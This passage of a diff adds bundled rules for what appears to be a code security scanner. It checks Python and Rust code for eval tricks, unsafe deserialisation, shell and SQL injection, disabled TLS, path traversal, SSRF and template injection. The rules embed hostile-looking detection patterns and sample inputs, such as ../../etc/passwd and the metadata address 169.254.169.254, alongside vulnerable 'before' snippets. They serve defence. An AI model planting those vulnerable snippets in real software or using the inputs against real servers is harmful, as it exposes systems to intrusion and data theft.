+            description: "getattr(__builtins__, 'eval') reaches eval() without writing its name. This is a common way to sneak code execution past reviewers. Anything passed to it runs as real Python code.",
+            fixDescription: "Remove the hidden call and use a safe parser for the data",
+            before: "getattr(__builtins__, 'eval')(text)",
+            after: "json.loads(text)"
+          }));
+        }
+      }
+    );
+    deserializeRule = pythonRule(
+      {
+        id: "webapp-py-unsafe-deserialize",
+        name: "Python: unsafe loading of saved data (pickle and friends)",
+        description: "Finds pickle, dill, marshal, shelve, joblib, jsonpickle, pandas.read_pickle, torch.load and numpy.load(allow_pickle=True).",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const sinks = [
+          ["pickle", ["load", "loads", "Unpickler"]],
+          ["cPickle", ["load", "loads", "Unpickler"]],
+          ["_pickle", ["load", "loads", "Unpickler"]],
+          ["dill", ["load", "loads"]],
+          ["cloudpickle", ["load", "loads"]],
+          ["marshal", ["load", "loads"]],
+          ["shelve", ["open"]],
+          ["joblib", ["load"]],
+          ["jsonpickle", ["decode"]],
+          ["pandas", ["read_pickle"]]
+        ];
+        for (const [module2, funcs] of sinks) {
+          for (const match of findAll(code, callPattern(code, module2, funcs))) {
+            const { args } = firstArgAt(code, match);
+            const severity = UNTRUSTED.test(args) ? "critical" : "high";
+            out.push(deserializeFinding(file2, match.index ?? 0, severity, module2));
+          }
+        }
+        for (const match of findAll(code, callPattern(code, "torch", ["load"]))) {
+          const { args } = firstArgAt(code, match);
+          if (/weights_only\s*=\s*True/.test(args)) continue;
+          out.push(deserializeFinding(file2, match.index ?? 0, UNTRUSTED.test(args) ? "critical" : "high", "torch"));
+        }
+        for (const match of findAll(code, callPattern(code, "numpy", ["load"]))) {
+          const { args } = firstArgAt(code, match);
+          if (!/allow_pickle\s*=\s*True/.test(args)) continue;
+          out.push(deserializeFinding(file2, match.index ?? 0, UNTRUSTED.test(args) ? "critical" : "high", "numpy"));
+        }
+      }
+    );
+    yamlRule = pythonRule(
+      {
+        id: "webapp-py-yaml-load",
+        name: "Python: yaml.load without a safe loader",
+        description: "Finds yaml.load / load_all without SafeLoader, and yaml.unsafe_load / full_load.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, callPattern(code, "yaml", ["load", "load_all"]))) {
+          const { args } = firstArgAt(code, match);
+          if (/Loader\s*=\s*(?:[\w.]*\.)?(?:Safe|CSafe|Base)Loader\b/.test(args)) continue;
+          out.push(yamlFinding(file2, match.index ?? 0, "high"));
+        }
+        for (const match of findAll(code, callPattern(code, "yaml", ["unsafe_load", "unsafe_load_all"]))) {
+          out.push(yamlFinding(file2, match.index ?? 0, "high"));
+        }
+        for (const match of findAll(code, callPattern(code, "yaml", ["full_load", "full_load_all"]))) {
+          out.push(yamlFinding(file2, match.index ?? 0, "medium"));
+        }
+      }
+    );
+    shellRule = pythonRule(
+      {
+        id: "webapp-py-shell-injection",
+        name: "Python: shell commands built from changing text",
+        description: "Finds subprocess with shell=True, os.system, os.popen, subprocess.getoutput and shell-style lists like ['sh', '-c', f'...'].",
+        severity: "critical"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, callPattern(code, "subprocess", ["run", "call", "Popen", "check_output", "check_call"]))) {
+          const { args, first } = firstArgAt(code, match);
+          const shellOn = /\bshell\s*=\s*True\b|["']shell["']\s*:\s*True\b/.test(args);
+          const shellList = /^\[\s*["'](?:sh|bash|zsh|dash|cmd(?:\.exe)?|powershell(?:\.exe)?|pwsh)["']\s*,\s*["'](?:-c|\/c|\/C|-Command|-command)["']/.test(first);
+          if (!shellOn && !shellList) continue;
+          const command = shellList ? first.replace(/^\[[^,]*,[^,]*,/, "") : first;
+          const fixed = shellList ? isPlainLiteral(command.replace(/\]\s*$/, "").trim()) : isPlainLiteral(command);
+          out.push(shellFinding(file2, match.index ?? 0, fixed ? "low" : "critical"));
+        }
+        const alwaysShell = [
+          ...findAll(code, callPattern(code, "os", ["system", "popen"])),
+          ...findAll(code, callPattern(code, "subprocess", ["getoutput", "getstatusoutput"])),
+          ...findAll(code, callPattern(code, "commands", ["getoutput", "getstatusoutput"])),
+          ...findAll(code, callPattern(code, "asyncio", ["create_subprocess_shell"])),
+          // __import__("os").system(...) is a hidden way to reach os.system
+          ...findAll(code, /__import__\s*\(\s*["']os["']\s*\)\s*\.\s*(?:system|popen)\s*\(/g)
+        ];
+        for (const match of alwaysShell) {
+          const { first } = firstArgAt(code, match);
+          if (isPlainLiteral(first)) continue;
+          out.push(shellFinding(file2, match.index ?? 0, "critical"));
+        }
+      }
+    );
+    sqlRule = pythonRule(
+      {
+        id: "webapp-py-sql-injection",
+        name: "Python: SQL built by gluing strings",
+        description: "Finds execute(), executemany(), read_sql(), raw(), extra() and SQLAlchemy text() given SQL made with f-strings, %, .format() or +.",
+        severity: "critical"
+      },
+      (file2, code, out) => {
+        const sinks = /\.\s*(?:execute|executemany|executescript|raw|extra|read_sql|read_sql_query|exec_driver_sql)\s*\(|(?<![\w.])(?:read_sql|read_sql_query)\s*\(/g;
+        const textSink = /\bfrom\s+sqlalchemy(?:\.\w+)*\s+import\b[^\n]*\btext\b/.test(code) ? /(?<![\w.])text\s*\(|\bsqlalchemy\s*\.\s*text\s*\(/g : /\bsqlalchemy\s*\.\s*text\s*\(/g;
+        for (const match of [...findAll(code, sinks), ...findAll(code, textSink)]) {
+          const { first } = firstArgAt(code, match);
+          const builtHere = isBuiltString(first) && SQL_WORDS.test(first);
+          const builtEarlier = /^\w+$/.test(first) && variableHoldsBuiltSql(code, first, match.index ?? 0);
+          if (!builtHere && !builtEarlier) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-sql-injection",
+            severity: "critical",
+            file: file2,
+            index: match.index ?? 0,
+            title: "SQL is built by gluing strings together",
+            description: "The SQL text is made with an f-string, % or + instead of passing values separately. If any value comes from a user, they can change the query itself, for example reading every account or deleting tables (SQL injection).",
+            fixDescription: "Put placeholders in the SQL and pass the values as a separate argument",
+            before: 'cur.execute(f"SELECT * FROM users WHERE id = {user_id}")',
+            after: 'cur.execute("SELECT * FROM users WHERE id = %s", (user_id,))'
+          }));
+        }
+      }
+    );
+    tlsRule = pythonRule(
+      {
+        id: "webapp-py-tls-off",
+        name: "Python: HTTPS certificate checks switched off",
+        description: "Finds verify=False, ssl._create_unverified_context, CERT_NONE and check_hostname=False.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const patterns = /\bverify\s*=\s*False\b|\bssl\s*\.\s*_create_unverified_context\b|\bCERT_NONE\b|\bcheck_hostname\s*=\s*False\b/g;
+        for (const match of findAll(code, patterns)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-tls-off",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "HTTPS certificate checking is switched off",
+            description: "Without the certificate check your program will talk to anyone pretending to be the real server. Someone on the same Wi-Fi, a bad router or a hacked network can read passwords and keys in the traffic and change the replies.",
+            fixDescription: "Remove verify=False / CERT_NONE; if you use a private certificate, point verify= at its file instead",
+            before: "requests.get(url, verify=False)",
+            after: 'requests.get(url, verify="/path/to/company-ca.pem")  # or just leave verify out'
+          }));
+        }
+      }
+    );
+    jwtRule = pythonRule(
+      {
+        id: "webapp-py-jwt-unverified",
+        name: "Python: login tokens (JWT) accepted without a signature check",
+        description: "Finds jwt.decode with verify_signature False, verify=False or the 'none' algorithm.",
+        severity: "critical"
+      },
+      (file2, code, out) => {
+        const patterns = /["']verify_signature["']\s*:\s*False\b|algorithms\s*=\s*\[[^\]]*["']none["']/gi;
+        for (const match of findAll(code, patterns)) {
+          out.push(jwtFinding(file2, match.index ?? 0));
+        }
+        for (const match of findAll(code, callPattern(code, "jwt", ["decode"]))) {
+          const { args } = firstArgAt(code, match);
+          if (!/\bverify\s*=\s*False\b/.test(args)) continue;
+          out.push(jwtFinding(file2, match.index ?? 0));
+        }
+      }
+    );
+    debugRule = pythonRule(
+      {
+        id: "webapp-py-debug-on",
+        name: "Python: web app debug mode switched on",
+        description: "Finds app.run(debug=True), use_debugger=True and Django DEBUG = True.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, /\.\s*run\s*\(|\brun_simple\s*\(/g)) {
+          const { args } = firstArgAt(code, match);
+          if (!/\b(?:debug|use_debugger)\s*=\s*True\b/.test(args)) continue;
+          out.push(debugFinding(file2, match.index ?? 0, "high"));
+        }
+        if (/INSTALLED_APPS|ALLOWED_HOSTS/.test(code) || /settings[\w-]*\.py$/i.test(file2.path)) {
+          for (const match of findAll(code, /^DEBUG\s*=\s*True\b/gm)) {
+            out.push(debugFinding(file2, match.index ?? 0, "medium"));
+          }
+        }
+      }
+    );
+    weakCryptoRule = pythonRule(
+      {
+        id: "webapp-py-weak-crypto",
+        name: "Python: weak hashing or guessable random numbers for secrets",
+        description: "Finds md5/sha1 used on passwords or tokens, random.* used to make tokens, and broken ciphers like DES, RC4 and ECB mode.",
+        severity: "medium"
+      },
+      (file2, code, out) => {
+        const secretWord = /\b(?:password|passwd|pwd|secret|token|api_?key|otp|pin|nonce|salt|session|reset|verification)\w*/i;
+        for (const match of findAll(code, /\bhashlib\s*\.\s*(?:md5|sha1)\s*\(|\bhashlib\s*\.\s*new\s*\(\s*["'](?:md5|sha1)["']/gi)) {
+          const line = lineTextAt(code, match.index ?? 0);
+          if (!secretWord.test(line)) continue;
+          const severity = /pass|pwd/i.test(line) ? "high" : "medium";
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-weak-crypto",
+            severity,
+            file: file2,
+            index: match.index ?? 0,
+            title: "md5/sha1 is used for a password or secret",
+            description: "md5 and sha1 are very fast, so a stolen list of hashes can be cracked by trying billions of guesses a second. They are also broken for signatures.",
+            fixDescription: "Hash passwords with bcrypt, argon2 or hashlib.scrypt; sign with hmac and sha256",
+            before: "hashlib.md5(password.encode()).hexdigest()",
+            after: "bcrypt.hashpw(password.encode(), bcrypt.gensalt())"
+          }));
+        }
+        for (const match of findAll(code, callPattern(code, "random", ["random", "randint", "choice", "choices", "randrange", "getrandbits", "sample", "uniform", "randbytes"]))) {
+          const line = lineTextAt(code, match.index ?? 0);
+          if (!secretWord.test(line)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-weak-crypto",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "Secret values are made with the guessable random module",
+            description: "Python's random module is not secret: after seeing a few of its numbers an attacker can predict the rest, including reset codes, session ids and API tokens.",
+            fixDescription: "Use the secrets module for anything secret",
+            before: "token = ''.join(random.choices(chars, k=32))",
+            after: "token = secrets.token_urlsafe(32)"
+          }));
+        }
+        for (const match of findAll(code, /\b(?:DES|DES3|ARC4|ARC2|Blowfish)\s*\.\s*new\s*\(|\bMODE_ECB\b|\balgorithms\s*\.\s*(?:TripleDES|ARC4|Blowfish)\s*\(|\bmodes\s*\.\s*ECB\s*\(/g)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-weak-crypto",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "A broken or outdated cipher is used",
+            description: "DES, RC4 and Blowfish are broken or too weak today, and ECB mode shows patterns in the data even when the key is strong.",
+            fixDescription: "Use AES-GCM or ChaCha20-Poly1305 (for example Fernet from the cryptography package)",
+            before: "AES.new(key, AES.MODE_ECB)",
+            after: "Fernet(key).encrypt(data)"
+          }));
+        }
+      }
+    );
+    pathRule = pythonRule(
+      {
+        id: "webapp-py-path-traversal",
+        name: "Python: file paths taken from a request, and unsafe tar extraction",
+        description: "Finds open(), send_file(), FileResponse(), os.path.join(), os.remove() and shutil given request values, and tarfile extractall() without a filter.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const sinks = /(?<![\w.])(?:open|send_file|FileResponse|Path)\s*\(|\bos\s*\.\s*(?:path\s*\.\s*join|remove|unlink|rmdir)\s*\(|\bshutil\s*\.\s*(?:rmtree|copy\w*|move)\s*\(/g;
+        const fromRequest = /\b(?:request|req)\s*\.\s*(?:args|form|values|files|json|GET|POST|query_params|path_params|data|get_json)\b|\bfilename\b\s*(?:=|\))?.*\brequest\b/;
+        for (const match of findAll(code, sinks)) {
+          const { args } = firstArgAt(code, match);
+          if (!fromRequest.test(args)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-path-traversal",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "A file path comes straight from the request",
+            description: "A visitor can send a name like ../../etc/passwd or ..\\..\\.env to reach files outside the folder you meant, and read your secrets or delete files.",
+            fixDescription: "Use werkzeug's safe_join / send_from_directory, or check the resolved path stays inside your folder",
+            before: "open(os.path.join('uploads', request.args['name']))",
+            after: "send_from_directory('uploads', request.args['name'])  # refuses ../ paths"
+          }));
+        }
+        if (/\btarfile\b/.test(code)) {
+          for (const match of findAll(code, /\.\s*extractall\s*\(/g)) {
+            const { args } = firstArgAt(code, match);
+            if (/\bfilter\s*=/.test(args)) continue;
+            out.push(makeLangFinding({
+              ruleId: "webapp-py-path-traversal",
+              severity: "medium",
+              file: file2,
+              index: match.index ?? 0,
+              title: "A tar archive is unpacked without a safety filter",
+              description: "A crafted .tar file can hold names like ../../home/user/.bashrc, so unpacking it can overwrite files anywhere on the computer.",
+              fixDescription: `Pass filter="data" (Python 3.12 and newer), or check every member's path before extracting`,
+              before: "tar.extractall(dest)",
+              after: 'tar.extractall(dest, filter="data")'
+            }));
+          }
+        }
+      }
+    );
+    ssrfRule = pythonRule(
+      {
+        id: "webapp-py-ssrf",
+        name: "Python: server fetches a web address the visitor chose",
+        description: "Finds requests, httpx and urlopen calls whose address comes from the request.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const sinks = /\b(?:requests|httpx)\s*\.\s*(?:get|post|put|patch|delete|head|options|request|stream)\s*\(|(?<![\w.])urlopen\s*\(|\burllib\s*\.\s*request\s*\.\s*(?:urlopen|Request)\s*\(/g;
+        for (const match of findAll(code, sinks)) {
+          const { first, args } = firstArgAt(code, match);
+          const target = /request\s*\($/.test(match[0]) ? splitArgs(args)[1] ?? "" : first;
+          if (!UNTRUSTED.test(target)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-ssrf",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "The server fetches an address the visitor chose",
+            description: "A visitor can make your server call internal addresses, such as the cloud metadata service at 169.254.169.254 or your database admin page, and see the reply (server-side request forgery).",
+            fixDescription: "Only allow addresses on a fixed list of hosts, and block private and local IP ranges",
+            before: "requests.get(request.args['url'])",
+            after: "url = check_allowed_host(request.args['url']); requests.get(url, timeout=5)"
+          }));
+        }
+      }
+    );
+    templateRule = pythonRule(
+      {
+        id: "webapp-py-template-injection",
+        name: "Python: templates or safe-HTML built from changing text",
+        description: "Finds render_template_string with changing text, Markup/mark_safe on built strings and autoescape=False.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, /(?<![\w.])(?:render_template_string|Template)\s*\(|\bjinja2\s*\.\s*Template\s*\(/g)) {
+          const { first, args } = firstArgAt(code, match);
+          if (first === "" || isPlainLiteral(first)) continue;
+          if (/^Template/.test(match[0]) && !UNTRUSTED.test(args)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-template-injection",
+            severity: UNTRUSTED.test(args) ? "critical" : "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "A template is built from changing text",
+            description: "Template code like {{ ... }} can reach Python itself. If a user can put text into the template (not just into its values), they can run commands on your server (server-side template injection).",
+            fixDescription: "Keep templates fixed and pass user text in as a value",
+            before: 'render_template_string(f"Hello {name}")',
+            after: 'render_template_string("Hello {{ name }}", name=name)'
+          }));
+        }
+        for (const match of findAll(code, /(?<![\w.])(?:Markup|mark_safe)\s*\(/g)) {
+          const { first } = firstArgAt(code, match);
+          if (first === "" || isPlainLiteral(first)) continue;
+          if (!isBuiltString(first) && !UNTRUSTED.test(first)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-template-injection",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "User text is marked as safe HTML",
+            description: "Markup() and mark_safe() switch off the template's protection. If the text includes anything a user typed, they can add <script> tags that run in other visitors' browsers (XSS).",
+            fixDescription: "Escape user text first (markupsafe.escape / format_html), or let the template handle it",
+            before: 'mark_safe(f"<b>{comment}</b>")',
+            after: 'format_html("<b>{}</b>", comment)'
+          }));
+        }
+        for (const match of findAll(code, /\bautoescape\s*=\s*False\b/g)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-template-injection",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "HTML escaping is switched off for templates",
+            description: "With autoescape off, every value shown in a page is treated as HTML, so any user text can inject scripts (XSS).",
+            fixDescription: "Use autoescape=True or select_autoescape()",
+            before: "Environment(autoescape=False)",
+            after: "Environment(autoescape=select_autoescape())"
+          }));
+        }
+      }
+    );
+    miscRule = pythonRule(
+      {
+        id: "webapp-py-insecure-file-handling",
+        name: "Python: unsafe temporary files and XML parsing",
+        description: "Finds tempfile.mktemp() and XML parsers with resolve_entities=True.",
+        severity: "medium"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, callPattern(code, "tempfile", ["mktemp"]))) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-insecure-file-handling",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "tempfile.mktemp() can be hijacked",
+            description: "mktemp() only picks a name; another program can create that file first and read or change what you write.",
+            fixDescription: "Use tempfile.NamedTemporaryFile() or mkstemp(), which create the file safely",
+            before: "path = tempfile.mktemp()",
+            after: "with tempfile.NamedTemporaryFile(delete=False) as f: path = f.name"
+          }));
+        }
+        for (const match of findAll(code, /\bresolve_entities\s*=\s*True\b/g)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-py-insecure-file-handling",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "XML parsing can read files from the server (XXE)",
+            description: "With entity resolving on, an uploaded XML file can pull in /etc/passwd or your .env and show it back to the attacker.",
+            fixDescription: "Use defusedxml, or create the parser with resolve_entities=False",
+            before: "etree.XMLParser(resolve_entities=True)",
+            after: "defusedxml.lxml.fromstring(data)"
+          }));
+        }
+      }
+    );
+    pythonRules = [
+      codeExecRule,
+      deserializeRule,
+      yamlRule,
+      shellRule,
+      sqlRule,
+      tlsRule,
+      jwtRule,
+      debugRule,
+      weakCryptoRule,
+      pathRule,
+      ssrfRule,
+      templateRule,
+      miscRule
+    ];
+  }
+});
+
+// src/rules/rust.ts
+function isRust(file2) {
+  return file2.type === "web-rust";
+}
+function rustRule(meta3, checker) {
+  return {
+    ...meta3,
+    // Every rule here counts toward the Web App score
+    category: "webapp",
+    check(file2) {
+      if (!isRust(file2)) return [];
+      const code = maskRust(file2.content);
+      const out = [];
+      checker(file2, code, out);
+      return onePerLine(out, meta3.id);
+    }
+  };
+}
+function statementBefore(code, index) {
+  let start = index;
+  while (start > 0 && index - start < 600 && !";{}".includes(code[start - 1])) start--;
+  return code.substring(start, index);
+}
+function isFixedString(arg) {
+  return /^&?\s*(?:"(?:[^"\\]|\\.)*"|r#*"[^]*?"#*)$/.test(arg.trim());
+}
+function commandFinding(file2, index, severity) {
+  return makeLangFinding({
+    ruleId: "webapp-rs-command-injection",
+    severity,
+    file: file2,
+    index,
+    title: "A shell command is built from changing text",
+    description: "When text runs through sh -c or cmd /C, characters like ; | & and $( ) start new commands. If any part comes from a user, a file name or the network, they can run their own commands on the machine.",
+    fixDescription: 'Call the program directly with Command::new("program").arg(value), one .arg() per value, and no shell',
+    before: 'Command::new("sh").arg("-c").arg(format!("convert {} out.png", name))',
+    after: 'Command::new("convert").arg(name).arg("out.png")'
+  });
+}
+var SECRET_WORD, unsafeRule, unwrapRule, commandRule, sqlRule2, tlsRule2, weakCryptoRule2, staticMutRule, pathRule2, rustRules;
+var init_rust = __esm({
+  "src/rules/rust.ts"() {
+    "use strict";
+    init_lang_source();
+    SECRET_WORD = /\b\w*(?:password|passwd|pwd|secret|token|api_?key|otp|nonce|salt|session)\w*\b/i;
+    unsafeRule = rustRule(
+      {
+        id: "webapp-rs-unsafe",
+        name: "Rust: unsafe code",
+        description: "Finds unsafe blocks, functions and impls, and rates them higher when they use raw pointers, transmute, from_raw_parts, get_unchecked or set_len.",
+        severity: "medium"
+      },
+      (file2, code, out) => {
+        const risky = /\b(?:transmute(?:_copy)?|from_raw_parts(?:_mut)?|get_unchecked(?:_mut)?|set_len|unwrap_unchecked|from_utf8_unchecked|uninitialized|zeroed|copy_nonoverlapping|offset|add|sub)\s*(?:::\s*<[^>]*>\s*)?\(|\bptr\s*::\s*(?:read|write)\w*\s*\(|\*\s*(?:mut|const)\s+\w|\bas\s+\*(?:mut|const)\b/;
+        for (const match of findAll(code, /\bunsafe\s*\{/g)) {
+          const open2 = (match.index ?? 0) + match[0].length - 1;
+          const body = readCallArgs(code, open2, 4e3);
+          const above = file2.content.substring(Math.max(0, (match.index ?? 0) - 300), match.index ?? 0);
+          const explained = /SAFETY\s*:/i.test(above.split("\n").slice(-4).join("\n"));
+          const severity = risky.test(body) ? explained ? "medium" : "high" : explained ? "low" : "medium";
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-unsafe",
+            severity,
+            file: file2,
+            index: match.index ?? 0,
+            title: risky.test(body) ? "unsafe block uses raw memory tricks" : "unsafe block switches off Rust's safety checks",
+            description: "Inside unsafe, Rust no longer stops out-of-bounds reads, use-after-free and similar bugs. A mistake here can crash the program or let an attacker read or change memory. Keep unsafe code tiny, explain why it is correct in a // SAFETY: comment, and test it with Miri.",
+            fixDescription: "Use the safe version (slice indexing, .get(), Vec methods, bytemuck/zerocopy) or wrap the unsafe part in a small checked function",
+            before: "unsafe { *ptr.add(i) }",
+            after: "slice.get(i).copied()  // returns None instead of reading past the end"
+          }));
+        }
+        for (const match of findAll(code, /\bunsafe\s+(?:extern\s+"[^"]*"\s+)?(?:fn|impl|trait)\b/g)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-unsafe",
+            severity: "low",
+            file: file2,
+            index: match.index ?? 0,
+            title: "An unsafe function, impl or trait is declared",
+            description: "Every caller must uphold rules the compiler can't check. Document them in a # Safety section so callers know what they promise.",
+            fixDescription: "Prefer a safe wrapper; if it must be unsafe, document the rules in a /// # Safety section",
+            before: "pub unsafe fn read_at(p: *const u8) -> u8",
+            after: "pub fn read_at(data: &[u8], i: usize) -> Option<u8>"
+          }));
+        }
+      }
+    );
+    unwrapRule = rustRule(
+      {
+        id: "webapp-rs-unwrap-untrusted",
+        name: "Rust: unwrap()/expect() on outside data",
+        description: "Finds unwrap() and expect() right after parsing, decoding or reading outside data (parse, from_str, serde from_*, from_utf8, read_line, env vars, headers, args).",
+        severity: "medium"
+      },
+      (file2, code, out) => {
+        const parsing = /\.\s*parse\s*(?:::\s*<[^>]*>)?\s*\(|\bfrom_str\s*\(|\bserde_\w+\s*::\s*from_\w+\s*\(|\b(?:toml|serde_yaml|serde_json|bincode|rmp_serde|ciborium|postcard)\s*::\s*(?:from_\w+|de\w*|decode\w*)\s*\(|\bfrom_utf8\s*\(|\bread_line\s*\(|\bread_to_string\s*\(|\benv\s*::\s*var\s*\(|\bargs\s*\(\s*\)|\.\s*headers\s*\(\s*\)|\bheaders\s*\.\s*get\s*\(|\bdecode\s*\(|\bUrl\s*::\s*parse\s*\(|\btry_into\s*\(|\btry_from\s*\(/;
+        for (const match of findAll(code, /\.\s*(?:unwrap|expect)\s*\(/g)) {
+          const head = statementBefore(code, match.index ?? 0);
+          if (!parsing.test(head)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-unwrap-untrusted",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "unwrap() on outside data can crash the program",
+            description: "If the input is wrong (a bad number, broken JSON, a missing header), unwrap() panics. In a server one bad request can take the service down or kill a worker thread, which an attacker can repeat on purpose (denial of service).",
+            fixDescription: "Handle the error with ? or match, and return a clear error to the caller",
+            before: "let n: u32 = input.parse().unwrap();",
+            after: "let n: u32 = input.parse().map_err(|_| Error::BadNumber)?;"
+          }));
+        }
+      }
+    );
+    commandRule = rustRule(
+      {
+        id: "webapp-rs-command-injection",
+        name: "Rust: shell commands built from changing text",
+        description: 'Finds Command::new("sh"/"bash"/"cmd"/"powershell") with -c, /C or -Command and a changing argument, and Command::new(format!(...)).',
+        severity: "critical"
+      },
+      (file2, code, out) => {
+        const shell = /\bCommand\s*::\s*new\s*\(\s*"(?:(?:\/usr)?\/bin\/)?(?:sh|bash|zsh|dash|cmd|cmd\.exe|powershell|powershell\.exe|pwsh)"\s*\)/gi;
+        for (const match of findAll(code, shell)) {
+          const nearby = code.substring(match.index ?? 0, (match.index ?? 0) + 900);
+          const nextCommand = nearby.substring(1).search(/\bCommand\s*::\s*new\s*\(/);
+          const chain = nextCommand === -1 ? nearby : nearby.substring(0, nextCommand + 1);
+          const runText = /"(?:-c|\/c|\/C|-Command|-command|-EncodedCommand)"/.test(chain);
+          if (!runText) continue;
+          const argTexts = [...findAll(chain, /\.\s*args?\s*\(/g)].map((m2) => readCallArgs(chain, (m2.index ?? 0) + m2[0].length - 1));
+          const changing = argTexts.some((arg) => arg.split(",").some((part) => part.replace(/^\s*&?\s*\[/, "").replace(/\]\s*$/, "").trim() !== "" && !isFixedString(part.replace(/^\s*&?\s*\[/, "").replace(/\]\s*$/, ""))));
+          if (!changing) continue;
+          const builtWithFormat = (arg) => /\bformat\s*!/.test(arg) || [...arg.matchAll(/&?\s*(\w+)/g)].some((m2) => new RegExp(`\\blet\\s+(?:mut\\s+)?${m2[1]}\\s*(?::[^=]+)?=\\s*format\\s*!`).test(code.substring(0, match.index ?? 0)));
+          const formatted = argTexts.some(builtWithFormat);
+          out.push(commandFinding(file2, match.index ?? 0, formatted ? "critical" : "high"));
+        }
+        for (const match of findAll(code, /\bCommand\s*::\s*new\s*\(/g)) {
+          const program3 = readCallArgs(code, (match.index ?? 0) + match[0].length - 1);
+          if (!/\bformat\s*!/.test(program3)) continue;
+          out.push(commandFinding(file2, match.index ?? 0, "high"));
+        }
+      }
+    );
+    sqlRule2 = rustRule(
+      {
+        id: "webapp-rs-sql-injection",
+        name: "Rust: SQL built with format!()",
+        description: "Finds query(), execute(), query_as(), prepare(), sql_query() and similar given SQL made with format!() or string joining.",
+        severity: "critical"
+      },
+      (file2, code, out) => {
+        const sinks = /\b(?:query|query_as|query_scalar|query_with|execute|execute_batch|batch_execute|query_row|query_one|query_opt|query_map|prepare|prepare_cached|sql_query|raw_sql)\s*(?:::\s*<[^>]*>\s*)?\(/g;
+        const sqlWords = /\b(?:select|insert|update|delete|drop|create|alter|where|from|into|values|union)\b/i;
+        for (const match of findAll(code, sinks)) {
+          const first = readCallArgs(code, (match.index ?? 0) + match[0].length - 1).split(",")[0] ?? "";
+          const formatted = /\bformat\s*!/.test(first) && sqlWords.test(first);
+          const name = first.replace(/^\s*&\s*/, "").replace(/\.\s*as_str\s*\(\s*\)\s*$/, "").trim();
+          const fromVariable = /^\w+$/.test(name) && new RegExp(`\\blet\\s+(?:mut\\s+)?${name}\\s*(?::[^=]+)?=\\s*(?:format\\s*!\\s*\\(\\s*"[^"]*${sqlWords.source}|"[^"]*${sqlWords.source}[^"]*"\\s*\\.\\s*to_(?:string|owned)\\s*\\(\\s*\\)\\s*\\+)`, "i").test(code.substring(0, match.index ?? 0));
+          const joined = sqlWords.test(first) && /"\s*\+\s*&|\.to_owned\s*\(\s*\)\s*\+/.test(first);
+          if (!formatted && !fromVariable && !joined) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-sql-injection",
+            severity: "critical",
+            file: file2,
+            index: match.index ?? 0,
+            title: "SQL is built with format!()",
+            description: "Putting values into SQL with format!() lets anyone who controls a value change the query itself, for example reading every user or deleting tables (SQL injection). Rust's type safety doesn't protect SQL text.",
+            fixDescription: "Use placeholders and .bind() (sqlx), params![] (rusqlite) or the query! macro",
+            before: `sqlx::query(&format!("SELECT * FROM users WHERE name = '{}'", name))`,
+            after: 'sqlx::query("SELECT * FROM users WHERE name = $1").bind(name)'
+          }));
+        }
+      }
+    );
+    tlsRule2 = rustRule(
+      {
+        id: "webapp-rs-tls-off",
+        name: "Rust: HTTPS certificate checks switched off",
+        description: "Finds danger_accept_invalid_certs(true), danger_accept_invalid_hostnames(true), SslVerifyMode::NONE and rustls verifiers that accept any certificate.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const patterns = /\bdanger_accept_invalid_(?:certs|hostnames)\s*\(\s*true\s*\)|\bSslVerifyMode\s*::\s*NONE\b|\bset_verify\s*\(\s*(?:openssl\s*::\s*ssl\s*::\s*)?SslVerifyMode\s*::\s*NONE|\.\s*dangerous\s*\(\s*\)\s*\.\s*set_certificate_verifier\s*\(|\b(?:NoCertificateVerification|NoVerifier|AcceptAnyCert\w*|InsecureVerifier|SkipServerVerification)\b/g;
+        for (const match of findAll(code, patterns)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-tls-off",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "HTTPS certificate checking is switched off",
+            description: "Without the certificate check your program will talk to anyone pretending to be the real server, so someone on the same network can read passwords and keys in the traffic and change the replies.",
+            fixDescription: "Remove the setting; for a private certificate, add it as a trusted root instead",
+            before: "Client::builder().danger_accept_invalid_certs(true)",
+            after: "Client::builder().add_root_certificate(company_ca)"
+          }));
+        }
+      }
+    );
+    weakCryptoRule2 = rustRule(
+      {
+        id: "webapp-rs-weak-crypto",
+        name: "Rust: weak hashing or predictable random numbers for secrets",
+        description: "Finds md5/sha1 on passwords or tokens, and seeded or small random generators (SmallRng, seed_from_u64, fastrand) used to make secrets.",
+        severity: "medium"
+      },
